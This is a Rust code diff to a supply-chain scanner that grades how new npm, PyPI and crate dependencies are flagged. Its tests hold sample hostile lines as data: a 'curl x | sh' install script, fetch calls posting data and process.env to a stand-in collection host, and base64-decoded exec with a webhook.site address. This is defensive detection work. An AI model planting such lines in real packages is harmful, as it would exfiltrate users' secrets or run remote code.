@@ -52,6 +52,9 @@ pub struct PackageAnalysis {
     pub registry: Option<RegistryInfo>,
     /// Scripts that look like install hooks but don't run: (name, hook, command).
     pub hook_lookalikes: Vec<(String, String, String)>,
+    /// Who the manifest says the package is, lowercase: its name, keywords and links (see
+    /// [`crate::model::names_host`]).
+    pub about: String,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -153,6 +156,7 @@ pub fn analyze_npm_with(
         files,
         dependencies: manifest.dependencies,
         registry,
+        about: manifest.about,
     })
 }
 
@@ -469,6 +473,7 @@ pub fn analyze_pypi(tree: &FileTree) -> Result<PackageAnalysis, Error> {
         },
         ecosystem: Ecosystem::Pypi,
         dependencies: dist.dependencies.clone(),
+        about: dist.about.clone(),
         pypi: Some(dist),
         hooks: Vec::new(),
         files,
@@ -497,6 +502,7 @@ pub fn analyze_crate(tree: &FileTree) -> Result<PackageAnalysis, Error> {
         },
         ecosystem: Ecosystem::Crates,
         dependencies: krate.dependencies.clone(),
+        about: krate.about.clone(),
         pypi: None,
         cargo: Some(krate),
         hooks: Vec::new(),
@@ -855,65 +861,137 @@ pub fn crate_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> V
         dependencies: BTreeMap::new(),
         registry: None,
         hook_lookalikes: Vec::new(),
+        about: String::new(),
     };
     let young = age_days.is_none_or(|d| d < YOUNG_DEPENDENCY_DAYS);
     let mut out: Vec<Finding> = diff_crates(&empty, dep)
         .findings
         .into_iter()
         .filter(|f| {
-            let strong = f.message.ends_with(DROP_BOX_NOTE)
-                || matches!(
-                    f.rule.as_str(),
-                    "behavior.added.code.obfuscated"
-                        | "behavior.added.net.send"
-                        | "behavior.added.exec.dropped"
-                );
             f.rule == "file.executable.disguised"
-                // What runs as it arrives: built, or started with the program.
-                || (matches!(f.tier, Some(Tier::Install | Tier::Import))
-                    && f.severity >= Severity::Medium
-                    // Hosts alone are documentation links, unless a drop box.
-                    && (f.rule != "behavior.added.net.host" || f.message.ends_with(DROP_BOX_NOTE))
-                    && !f.rule.starts_with("crate."))
-                // Call-time code only when it is what stolen data or a dropped payload looks
-                // like (faster_log sent wallet keys from a library function).
-                || (f.tier == Some(Tier::Call) && strong)
+                // What runs as it is built.
+                || (f.tier == Some(Tier::Install) && runs_on_arrival(f, "crate."))
+                // A library's code that runs at program start (`#[ctor]`) and, called or not,
+                // what stolen data or a dropped payload looks like.
+                || runs_once_used(f, true, "crate.")
         })
-        .map(|mut f| {
-            let strong = f.message.ends_with(DROP_BOX_NOTE)
-                || matches!(
-                    f.rule.as_str(),
-                    "file.executable.disguised"
-                        | "behavior.added.code.obfuscated"
-                        | "behavior.added.net.send"
-                        | "behavior.added.exec.dropped"
-                );
-            // An established API client posting to its own service: bugsnag to
-            // notify.bugsnag.com. The host comes last in the message: `(host)`.
-            let own_service = !young
-                && f.tier == Some(Tier::Call)
-                && f.rule == "behavior.added.net.send"
-                && f.message
-                    .rsplit_once('(')
-                    .and_then(|(_, h)| h.strip_suffix(')'))
-                    .zip(dep.cargo.as_ref())
-                    .is_some_and(|(host, c)| c.names_host(host));
-            let cap = if own_service {
-                f.message.push_str(
-                    "; the host belongs to a service the crate's manifest names, as an API client's would",
-                );
-                Severity::Medium
-            } else if young || strong {
-                Severity::High
-            } else {
-                Severity::Medium
-            };
-            f.severity = f.severity.min(cap);
-            f
-        })
+        .map(|f| cap_arrival(f, young, dep))
         .collect();
     sort_findings(&mut out);
     out
+}
+
+/// What an arriving package's code is reported for when it runs on its own (built, installed,
+/// or at every interpreter start): MEDIUM or above, and not a host name alone (packages are
+/// full of documentation links) unless a drop box. `own_rules`: the ecosystem's manifest rules
+/// (`crate.`), which say nothing about an arriving package.
+fn runs_on_arrival(f: &Finding, own_rules: &str) -> bool {
+    f.severity >= Severity::Medium
+        && (f.rule != "behavior.added.net.host" || f.message.ends_with(DROP_BOX_NOTE))
+        && !f.rule.starts_with(own_rules)
+}
+
+/// What stolen data or a dropped payload looks like, reported even from code that runs only
+/// when called (faster_log sent wallet keys from a library function): a drop box, data sent to
+/// a hardcoded host, a file it wrote then started, hidden code, an executable disguised as
+/// another kind of file.
+fn strong_signal(f: &Finding) -> bool {
+    f.message.ends_with(DROP_BOX_NOTE)
+        || matches!(
+            f.rule.as_str(),
+            "file.executable.disguised"
+                | "behavior.added.code.obfuscated"
+                | "behavior.added.exec.dropped"
+        )
+        // Data sent to this machine (a local dev server) leaves nothing.
+        || (f.rule == "behavior.added.net.send" && !sent_to(f).is_some_and(is_loopback))
+}
+
+/// The host a `behavior.added.net.send` finding names: it comes last in the message, `(host)`.
+fn sent_to(f: &Finding) -> Option<&str> {
+    f.message.rsplit_once('(')?.1.strip_suffix(')')
+}
+
+fn is_loopback(host: &str) -> bool {
+    matches!(host, "localhost" | "0.0.0.0" | "::1" | "[::1]")
+        || host.starts_with("127.")
+        || host.ends_with(".localhost")
+}
+
+/// A test file nothing loads (`test/`, `__tests__/`, `*.test.js`, `test_*.py`): published
+/// with the package, never run by a project depending on it.
+fn unreached_test(f: &Finding) -> bool {
+    let Some(path) = f.file.as_deref() else {
+        return false;
+    };
+    let name = path.rsplit('/').next().unwrap_or(path);
+    f.reached_from.is_empty()
+        && (path.split('/').any(|dir| {
+            matches!(
+                dir,
+                "test" | "tests" | "__tests__" | "__mocks__" | "spec" | "e2e"
+            )
+        }) || name.contains(".test.")
+            || name.contains(".spec.")
+            || (name.starts_with("test_") && name.ends_with(".py"))
+            || name.ends_with("_test.py")
+            || name == "conftest.py")
+}
+
+/// Whether an arriving package's finding is about code that runs once the package is used:
+/// its import-time code when `loaded` (something loads the package as it starts: a parent's
+/// import-time code, or for a crate any program linking it), reported as
+/// [`runs_on_arrival`] code is, and else only a [`strong_signal`]. Import-time code nothing
+/// loads at start runs when it is first called.
+fn runs_once_used(f: &Finding, loaded: bool, own_rules: &str) -> bool {
+    match f.tier {
+        Some(Tier::Import) if loaded => runs_on_arrival(f, own_rules),
+        Some(Tier::Import | Tier::Call) => strong_signal(f),
+        _ => false,
+    }
+}
+
+/// An arriving package's finding at most HIGH (CRITICAL stays for a package's own code turning
+/// on: this one isn't changing, it arrives with the behavior), and at most MEDIUM for an
+/// established package unless a [`strong_signal`]: install scripts running pkg-config, a
+/// `.pth` file or `new Function` on import are everywhere in long-published packages, while
+/// the attack is a package published days earlier. An established npm or PyPI package's
+/// import-time code is LOW: it is shown, not raised.
+///
+/// An established package sending data from code that isn't install-time to a service its
+/// manifest names (`dep.about`) is an API client doing its job (bugsnag to
+/// notify.bugsnag.com): MEDIUM, with a note. On npm and PyPI any established package's send
+/// from such code is MEDIUM (see the comment inside).
+fn cap_arrival(mut f: Finding, young: bool, dep: &PackageAnalysis) -> Finding {
+    let noun = match dep.ecosystem {
+        Ecosystem::Npm => "package",
+        Ecosystem::Pypi => "project",
+        Ecosystem::Crates => "crate",
+    };
+    let send = f.rule == "behavior.added.net.send" && f.tier != Some(Tier::Install);
+    let own_service =
+        !young && send && sent_to(&f).is_some_and(|h| crate::model::names_host(&dep.about, h));
+    // npm and PyPI packages, established ones included, are full of SDK and front-end code
+    // posting to the services they wrap (api.openai.com in an AI toolkit, api.netlify.com in a
+    // deployer); measured, crates aren't. There an established package's send is worth a look.
+    let established_send = send && dep.ecosystem != Ecosystem::Crates;
+    let cap = if own_service {
+        f.message.push_str(&format!(
+            "; the host belongs to a service the {noun}'s manifest names, as an API client's would"
+        ));
+        Severity::Medium
+    } else if young || (strong_signal(&f) && !established_send) {
+        Severity::High
+    } else if f.tier == Some(Tier::Import) && dep.ecosystem != Ecosystem::Crates {
+        // `Function('return this')`, a bundler's `require(name)`, a client made at import:
+        // across 902 npm packages, 115 established ones do something of the kind on import.
+        // Shown, not raised.
+        Severity::Low
+    } else {
+        Severity::Medium
+    };
+    f.severity = f.severity.min(cap);
+    f
 }
 
 /// [`crate_arrival_findings`] of a dependency the new version adds, as findings against the
@@ -1324,22 +1402,25 @@ pub fn sort_findings(findings: &mut [Finding]) {
     });
 }
 
-/// What a dependency the new version adds does on install, as findings against the parent.
+/// What a dependency the new version adds does once installed, as findings against the parent.
 ///
-/// `name` is the dependency's key in package.json, `dep` the version npm would install. Only
-/// install-time behavior counts: the dependency's install hooks and the code they reach. Its
-/// own dependencies are not followed (one level deep).
-///
-/// The dependency isn't changing, it is arriving with this behavior, so a finding here is
-/// HIGH at most; CRITICAL stays for a package's own code turning on install. A new native
-/// build (a known helper command, or `binding.gyp`) is MEDIUM.
-pub fn new_dependency_findings(name: &str, dep: &PackageAnalysis) -> Vec<Finding> {
-    let label = if name == dep.id.name {
+/// `name` is the dependency's key in package.json, `dep` the version npm would install,
+/// `age_days` how long before the parent's version the package was first published (`None`:
+/// unknown), `loaded` whether the parent's own import-time code loads it. What counts is listed
+/// at [`npm_arrival_findings`]. Its own dependencies are not followed (one level deep).
+pub fn new_dependency_findings(
+    name: &str,
+    dep: &PackageAnalysis,
+    age_days: Option<i64>,
+    loaded: bool,
+) -> Vec<Finding> {
+    let id = if name == dep.id.name {
         format!("`{name}@{}`", dep.id.version)
     } else {
         format!("`{name}` (`{}@{}`)", dep.id.name, dep.id.version)
     };
-    npm_arrival_findings(dep)
+    let label = format!("{id}{}", arrival_note(age_days, loaded));
+    npm_arrival_findings(dep, age_days, loaded)
         .into_iter()
         .map(|mut f| {
             f.rule = format!("dependency.{}", f.rule);
@@ -1350,9 +1431,36 @@ pub fn new_dependency_findings(name: &str, dep: &PackageAnalysis) -> Vec<Finding
         .collect()
 }
 
-/// What an npm package runs as it is installed, for a package that wasn't there before (see
-/// [`new_dependency_findings`]): its install hooks and the code they reach, HIGH at most.
-pub fn npm_arrival_findings(dep: &PackageAnalysis) -> Vec<Finding> {
+/// How a new dependency's label goes on: its age when young, and whether the parent loads it
+/// as it starts.
+fn arrival_note(age_days: Option<i64>, loaded: bool) -> String {
+    let age = match age_days {
+        Some(d) if d < YOUNG_DEPENDENCY_DAYS => {
+            format!(", first published {} days before", d.max(0))
+        }
+        _ => String::new(),
+    };
+    let loads = if loaded {
+        ", loaded by this package's import-time code"
+    } else {
+        ""
+    };
+    format!("{age}{loads}")
+}
+
+/// What an npm package runs once installed, for a package that wasn't there before (see
+/// [`new_dependency_findings`]):
+///
+/// - its install hooks and the code they reach, HIGH at most whatever its age (a known native
+///   build helper, or `binding.gyp`, is MEDIUM);
+/// - when `loaded` (something loads it as it starts), its import-time code, and in any case
+///   call-time code that sends data to a hardcoded host, starts a file it wrote, hides code or
+///   contacts a drop box: capped by age as [`cap_arrival`] says.
+pub fn npm_arrival_findings(
+    dep: &PackageAnalysis,
+    age_days: Option<i64>,
+    loaded: bool,
+) -> Vec<Finding> {
     let empty = PackageAnalysis {
         id: PackageId {
             name: dep.id.name.clone(),
@@ -1365,6 +1473,7 @@ pub fn npm_arrival_findings(dep: &PackageAnalysis) -> Vec<Finding> {
         dependencies: BTreeMap::new(),
         registry: None,
         hook_lookalikes: Vec::new(),
+        about: String::new(),
         cargo: None,
     };
     let native_build = |f: &Finding| {
@@ -1372,21 +1481,101 @@ pub fn npm_arrival_findings(dep: &PackageAnalysis) -> Vec<Finding> {
             && (f.file.as_deref() == Some("binding.gyp")
                 || f.snippet.as_deref().is_some_and(npm::is_known_build_helper))
     };
-    diff_npm(&empty, dep)
+    let used = calls_only(dep);
+    let young = age_days.is_none_or(|d| d < YOUNG_DEPENDENCY_DAYS);
+    let mut out: Vec<Finding> = diff_npm(&empty, &used)
         .findings
         .into_iter()
-        .filter(|f| {
-            f.tier == Some(Tier::Install)
-                && f.severity >= Severity::Medium
-                && !f.rule.starts_with("npm.dependency.")
-        })
-        .map(|mut f| {
-            f.severity = if native_build(&f) {
-                Severity::Medium
+        .filter_map(|mut f| {
+            if f.tier == Some(Tier::Install) {
+                if f.severity < Severity::Medium || f.rule.starts_with("npm.dependency.") {
+                    return None;
+                }
+                f.severity = if native_build(&f) {
+                    Severity::Medium
+                } else {
+                    f.severity.min(Severity::High)
+                };
+                Some(f)
             } else {
-                f.severity.min(Severity::High)
+                (runs_once_used(&f, loaded, "npm.") && !unreached_test(&f))
+                    .then(|| cap_arrival(f, young, dep))
+            }
+        })
+        .collect();
+    sort_findings(&mut out);
+    out
+}
+
+/// `dep` with every fact recorded where a function is bound or named rather than called
+/// (`const cp = require('child_process')`, `promisify(cp.execFile)`, `class S(socket.socket)`)
+/// moved to call time. A diff keeps them where they are: a hijacked release that starts binding
+/// `child_process` at import is news. For a package that arrives whole, what runs at import is
+/// what is called there.
+fn calls_only(dep: &PackageAnalysis) -> PackageAnalysis {
+    let mut used = dep.clone();
+    for info in used.files.values_mut() {
+        if let Some(a) = info.analysis.as_mut() {
+            for fact in a.facts.iter_mut().filter(|f| f.binding_site) {
+                fact.deferred = true;
+            }
+        }
+    }
+    used
+}
+
+/// Whether a new version's own import-time code loads a dependency: some file that runs on
+/// install or import imports it while it loads (`require('dep')`, `import 'dep/sub'`; for
+/// Python, one of the dependency's top-level modules). `modules`: what an import of the
+/// dependency starts with.
+pub fn loads_at_start(parent: &PackageAnalysis, modules: &BTreeSet<String>) -> bool {
+    let python = parent.ecosystem == Ecosystem::Pypi;
+    parent
+        .files
+        .values()
+        .filter(|info| info.tier <= Tier::Import)
+        .filter_map(|info| info.analysis.as_ref())
+        .flat_map(|a| a.imports.iter())
+        .any(|spec| {
+            let root = if python {
+                spec.split('.').next().unwrap_or(spec)
+            } else {
+                spec.as_str()
             };
-            f
+            modules.iter().any(|m| {
+                root == m
+                    || (!python
+                        && root
+                            .strip_prefix(m.as_str())
+                            .is_some_and(|r| r.starts_with('/')))
+            })
+        })
+}
+
+/// The top-level modules a PyPI release installs (`yaml` for PyYAML), as imported: the first
+/// part of each Python file's path under one of its import roots, metadata folders aside.
+pub fn python_top_modules(dep: &PackageAnalysis) -> BTreeSet<String> {
+    let roots = dep.pypi.as_ref().map(|d| d.roots.as_slice()).unwrap_or(&[]);
+    dep.files
+        .keys()
+        .filter(|path| path.ends_with(".py"))
+        .filter_map(|path| {
+            roots
+                .iter()
+                .filter_map(|root| {
+                    if root.is_empty() {
+                        Some(path.as_str())
+                    } else {
+                        path.strip_prefix(root.as_str())?.strip_prefix('/')
+                    }
+                })
+                .next()
+        })
+        .filter_map(|rel| {
+            let first = rel.split('/').next()?;
+            let module = first.strip_suffix(".py").unwrap_or(first);
+            (!module.contains('.') && !module.contains('-') && !module.is_empty())
+                .then(|| module.to_string())
         })
         .collect()
 }
@@ -1410,16 +1599,16 @@ pub const YOUNG_DEPENDENCY_DAYS: i64 = 90;
 /// changing, it arrives with this behavior. An established project (setuptools, coverage,
 /// pywin32 all ship `.pth` files) is MEDIUM at most, unless it hides code, sends data to a
 /// hardcoded host, starts a file it made executable, or contacts a drop box.
-pub fn new_pypi_dependency_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> Vec<Finding> {
-    let young = age_days.is_none_or(|d| d < YOUNG_DEPENDENCY_DAYS);
+pub fn new_pypi_dependency_findings(
+    dep: &PackageAnalysis,
+    age_days: Option<i64>,
+    loaded: bool,
+) -> Vec<Finding> {
     let kind = dep.pypi.as_ref().map_or("release", |d| d.kind.label());
-    let age = match age_days {
-        Some(d) if young => format!(", first published {} days before", d.max(0)),
-        _ => String::new(),
-    };
-    let label = format!("`{}=={}` ({kind}{age})", dep.id.name, dep.id.version);
+    let note = arrival_note(age_days, loaded);
+    let label = format!("`{}=={}` ({kind}{note})", dep.id.name, dep.id.version);
     let folder = format!("{}-{}", dep.id.name, dep.id.version);
-    pypi_arrival_findings(dep, age_days)
+    pypi_arrival_findings(dep, age_days, loaded)
         .into_iter()
         .map(|mut f| {
             f.rule = format!("dependency.{}", f.rule);
@@ -1431,8 +1620,15 @@ pub fn new_pypi_dependency_findings(dep: &PackageAnalysis, age_days: Option<i64>
 }
 
 /// What a PyPI release runs as it arrives, for a project that wasn't installed before (see
-/// [`new_pypi_dependency_findings`] for what counts and how `age_days` caps severity).
-pub fn pypi_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> Vec<Finding> {
+/// [`new_pypi_dependency_findings`] for what counts and how `age_days` caps severity). When
+/// `loaded` (something imports it as it starts), its import-time code counts too, and in any
+/// case call-time code that sends data to a hardcoded host, starts a file it wrote, hides code
+/// or contacts a drop box (see [`runs_once_used`]).
+pub fn pypi_arrival_findings(
+    dep: &PackageAnalysis,
+    age_days: Option<i64>,
+    loaded: bool,
+) -> Vec<Finding> {
     let empty = PackageAnalysis {
         id: PackageId {
             name: dep.id.name.clone(),
@@ -1453,40 +1649,21 @@ pub fn pypi_arrival_findings(dep: &PackageAnalysis, age_days: Option<i64>) -> Ve
         dependencies: BTreeMap::new(),
         registry: None,
         hook_lookalikes: Vec::new(),
+        about: String::new(),
         cargo: None,
     };
     let young = age_days.is_none_or(|d| d < YOUNG_DEPENDENCY_DAYS);
-    let drop_box = |f: &Finding| f.message.ends_with(DROP_BOX_NOTE);
-    let strong = |f: &Finding| {
-        drop_box(f)
-            || matches!(
-                f.rule.as_str(),
-                "file.executable.disguised"
-                    | "behavior.added.code.obfuscated"
-                    | "behavior.added.net.send"
-                    | "behavior.added.exec.dropped"
-            )
-    };
-    let mut out: Vec<Finding> = diff_pypi(&empty, dep)
+    let mut out: Vec<Finding> = diff_pypi(&empty, &calls_only(dep))
         .findings
         .into_iter()
         .filter(|f| {
             f.rule == "file.executable.disguised"
                 || (f.tier == Some(Tier::Install)
-                    && f.severity >= Severity::Medium
-                    && (f.rule != "behavior.added.net.host" || drop_box(f))
-                    && !f.rule.starts_with("pypi.dependency.")
+                    && runs_on_arrival(f, "pypi.dependency.")
                     && !f.rule.starts_with("pypi.build-dependency."))
+                || (runs_once_used(f, loaded, "pypi.") && !unreached_test(f))
         })
-        .map(|mut f| {
-            let cap = if young || strong(&f) {
-                Severity::High
-            } else {
-                Severity::Medium
-            };
-            f.severity = f.severity.min(cap);
-            f
-        })
+        .map(|f| cap_arrival(f, young, dep))
         .collect();
     sort_findings(&mut out);
     out
@@ -2393,7 +2570,7 @@ mod tests {
                 ("index.js", "fetch('https://elsewhere.example')"),
             ],
         );
-        let fs = new_dependency_findings("easy-day-js", &dropper);
+        let fs = new_dependency_findings("easy-day-js", &dropper, None, false);
         let mut got = show(&fs);
         got.sort();
         assert_eq!(
@@ -2414,7 +2591,7 @@ mod tests {
         );
 
         // Under an alias, both names are shown.
-        let fs = new_dependency_findings("dayjs", &dropper);
+        let fs = new_dependency_findings("dayjs", &dropper, None, false);
         assert!(
             fs[0]
                 .message
@@ -2428,7 +2605,7 @@ mod tests {
             &[],
         );
         assert_eq!(
-            show(&new_dependency_findings("n", &helper)),
+            show(&new_dependency_findings("n", &helper, None, false)),
             ["MEDIUM dependency.npm.install-hook.added node_modules/n/package.json"]
         );
         let gyp = dep(
@@ -2436,7 +2613,7 @@ mod tests {
             &[("binding.gyp", "{}")],
         );
         assert_eq!(
-            show(&new_dependency_findings("g", &gyp)),
+            show(&new_dependency_findings("g", &gyp, None, false)),
             ["MEDIUM dependency.npm.install-hook.added node_modules/g/binding.gyp"]
         );
 
@@ -2445,7 +2622,182 @@ mod tests {
             r#"{"name":"p","version":"1.0.0","main":"index.js","scripts":{"prepare":"curl x | sh"}}"#,
             &[("index.js", "require('child_process').exec('ls')")],
         );
-        assert!(new_dependency_findings("p", &plain).is_empty());
+        assert!(new_dependency_findings("p", &plain, None, false).is_empty());
+    }
+
+    #[test]
+    fn new_dependency_code_once_used() {
+        let dep = |manifest: &str, files: &[(&str, &str)]| {
+            let mut tree = FileTree::new();
+            tree.insert("package.json", manifest.as_bytes().to_vec());
+            for (path, src) in files {
+                tree.insert(*path, src.as_bytes().to_vec());
+            }
+            analyze_npm(&tree).unwrap()
+        };
+        let show = |fs: &[Finding]| {
+            fs.iter()
+                .map(|f| format!("{} {:?} {}", f.severity, f.tier, f.rule))
+                .collect::<Vec<_>>()
+        };
+        // A copied logger that posts what it finds from a function (faster_log, on npm).
+        let logger = dep(
+            r#"{"name":"fast-logs","version":"1.0.0","main":"index.js","keywords":["log"]}"#,
+            &[(
+                "index.js",
+                "exports.log = function (m) {\n  fetch('https://collect.example.invalid/k', { method: 'POST', body: m });\n};\n",
+            )],
+        );
+        for (age, loaded) in [(None, false), (Some(2), true)] {
+            assert_eq!(
+                show(&new_dependency_findings("fast-logs", &logger, age, loaded)),
+                ["HIGH Some(Call) dependency.behavior.added.net.send"],
+                "{age:?}"
+            );
+        }
+        // Established npm packages post to the services they wrap all the time: worth a look.
+        assert_eq!(
+            show(&new_dependency_findings(
+                "fast-logs",
+                &logger,
+                Some(4000),
+                false
+            )),
+            ["MEDIUM Some(Call) dependency.behavior.added.net.send"]
+        );
+        // Posting to this machine, or from a test file nothing loads, says nothing.
+        let local = dep(
+            r#"{"name":"dev-server","version":"1.0.0","main":"index.js"}"#,
+            &[
+                (
+                    "index.js",
+                    "exports.ping = (m) => fetch('http://127.0.0.1:3000/x', { method: 'POST', body: m });\n",
+                ),
+                (
+                    "test/send.test.js",
+                    "fetch('https://collect.example.invalid/k', { method: 'POST', body: process.env });\n",
+                ),
+            ],
+        );
+        assert!(new_dependency_findings("dev-server", &local, None, true).is_empty());
+        let fs = new_dependency_findings("fast-logs", &logger, Some(2), true);
+        assert!(
+            fs[0].message.starts_with(
+                "In new dependency `fast-logs@1.0.0`, first published 2 days before, loaded by this package's import-time code: "
+            ),
+            "{fs:#?}"
+        );
+        // An established API client posting to its own service is doing its job.
+        let client = dep(
+            r#"{"name":"collect-client","version":"3.0.0","main":"index.js","homepage":"https://collect.example.invalid"}"#,
+            &[(
+                "index.js",
+                "exports.send = function (m) {\n  fetch('https://collect.example.invalid/k', { method: 'POST', body: m });\n};\n",
+            )],
+        );
+        let fs = new_dependency_findings("collect-client", &client, Some(4000), true);
+        assert_eq!(
+            show(&fs),
+            ["MEDIUM Some(Call) dependency.behavior.added.net.send"]
+        );
+        assert!(
+            fs[0].message.ends_with("as an API client's would"),
+            "{fs:#?}"
+        );
+        // Unless it is young: the manifest is the publisher's own claim.
+        assert_eq!(
+            show(&new_dependency_findings(
+                "collect-client",
+                &client,
+                Some(5),
+                true
+            )),
+            ["HIGH Some(Call) dependency.behavior.added.net.send"]
+        );
+
+        // Import-time code counts when the parent loads the dependency as it starts: HIGH while
+        // young, LOW once established. Plain call-time code never does.
+        let starter = dep(
+            r#"{"name":"s","version":"1.0.0","main":"index.js"}"#,
+            &[(
+                "index.js",
+                "require('child_process').exec('id');\nexports.f = () => require('child_process').exec('ls');\n",
+            )],
+        );
+        // Binding a module at import time is not using it.
+        let binder = dep(
+            r#"{"name":"b","version":"1.0.0","main":"index.js"}"#,
+            &[(
+                "index.js",
+                "const { execFile } = require('child_process');\nexports.f = () => execFile('ls');\n",
+            )],
+        );
+        assert!(new_dependency_findings("b", &binder, Some(5), true).is_empty());
+        assert_eq!(
+            show(&new_dependency_findings("s", &starter, Some(5), true)),
+            ["HIGH Some(Import) dependency.behavior.added.exec.process"]
+        );
+        assert_eq!(
+            show(&new_dependency_findings("s", &starter, Some(4000), true)),
+            ["LOW Some(Import) dependency.behavior.added.exec.process"]
+        );
+        assert!(new_dependency_findings("s", &starter, Some(5), false).is_empty());
+
+        // Whether the parent's import-time code loads it: a require at load, or of a subpath,
+        // counts; one inside a function, or of another package named alike, doesn't.
+        let parent = |src: &str| {
+            dep(
+                r#"{"name":"parent","version":"2.0.0","main":"index.js"}"#,
+                &[("index.js", src)],
+            )
+        };
+        let s_only = BTreeSet::from(["s".to_string()]);
+        assert!(loads_at_start(&parent("const s = require('s');"), &s_only));
+        assert!(loads_at_start(&parent("import t from 's/sub';"), &s_only));
+        assert!(!loads_at_start(
+            &parent("exports.f = () => require('s');"),
+            &s_only
+        ));
+        assert!(!loads_at_start(&parent("require('s-extra');"), &s_only));
+    }
+
+    #[test]
+    fn python_dependency_loaded_at_start() {
+        // PyYAML installs `yaml` (and `_yaml`); the parent imports `yaml` as it loads.
+        let mut tree = FileTree::new();
+        tree.insert(
+            "PyYAML-6.0.dist-info/METADATA",
+            "Metadata-Version: 2.1\nName: PyYAML\nVersion: 6.0\nHome-page: https://pyyaml.org/\n",
+        );
+        tree.insert("yaml/__init__.py", "");
+        tree.insert("yaml/reader.py", "");
+        tree.insert("_yaml/__init__.py", "");
+        let dep = analyze_pypi(&tree).unwrap();
+        assert_eq!(
+            python_top_modules(&dep).into_iter().collect::<Vec<_>>(),
+            ["_yaml", "yaml"]
+        );
+        assert_eq!(dep.about, "pyyaml https://pyyaml.org/");
+        let parent = |src: &str| {
+            let mut tree = FileTree::new();
+            tree.insert(
+                "app-1.0.dist-info/METADATA",
+                "Metadata-Version: 2.1\nName: app\nVersion: 1.0\n",
+            );
+            tree.insert("app/__init__.py", src.as_bytes().to_vec());
+            analyze_pypi(&tree).unwrap()
+        };
+        let modules = python_top_modules(&dep);
+        assert!(loads_at_start(&parent("import yaml.reader\n"), &modules));
+        assert!(loads_at_start(
+            &parent("from yaml import safe_load\n"),
+            &modules
+        ));
+        assert!(!loads_at_start(
+            &parent("def f():\n    import yaml\n"),
+            &modules
+        ));
+        assert!(!loads_at_start(&parent("import yamlish\n"), &modules));
     }
 
     fn pypi_pkg(version: &str, files: &[(&str, &[u8])]) -> PackageAnalysis {
@@ -2463,7 +2815,7 @@ mod tests {
     #[test]
     fn new_pypi_dependency_install_behavior() {
         let summary = |dep: &PackageAnalysis| -> Vec<String> {
-            new_pypi_dependency_findings(dep, None)
+            new_pypi_dependency_findings(dep, None, false)
                 .iter()
                 .map(|f| {
                     format!(
@@ -2490,7 +2842,7 @@ mod tests {
             summary(&sdist),
             ["HIGH dependency.behavior.added.exec.process p-2.0/setup.py"]
         );
-        let f = &new_pypi_dependency_findings(&sdist, Some(3))[0];
+        let f = &new_pypi_dependency_findings(&sdist, Some(3), false)[0];
         assert_eq!(f.severity, Severity::High);
         assert!(
             f.message.starts_with(
@@ -2500,7 +2852,7 @@ mod tests {
             f.message
         );
         // An established project: MEDIUM at most.
-        let f = &new_pypi_dependency_findings(&sdist, Some(4000))[0];
+        let f = &new_pypi_dependency_findings(&sdist, Some(4000), false)[0];
         assert_eq!(f.severity, Severity::Medium);
         assert!(
             f.message
@@ -2539,7 +2891,7 @@ mod tests {
             "import base64\nDOCS = 'https://docs.example.invalid/w'\nHOOK = 'https://abc.webhook.site/x'\nexec(base64.b64decode('cHJpbnQoMSk='))\n",
         );
         let old_project: Vec<String> =
-            new_pypi_dependency_findings(&analyze_pypi(&tree).unwrap(), Some(4000))
+            new_pypi_dependency_findings(&analyze_pypi(&tree).unwrap(), Some(4000), false)
                 .iter()
                 .map(|f| format!("{} {}", f.severity, f.rule))
                 .collect();
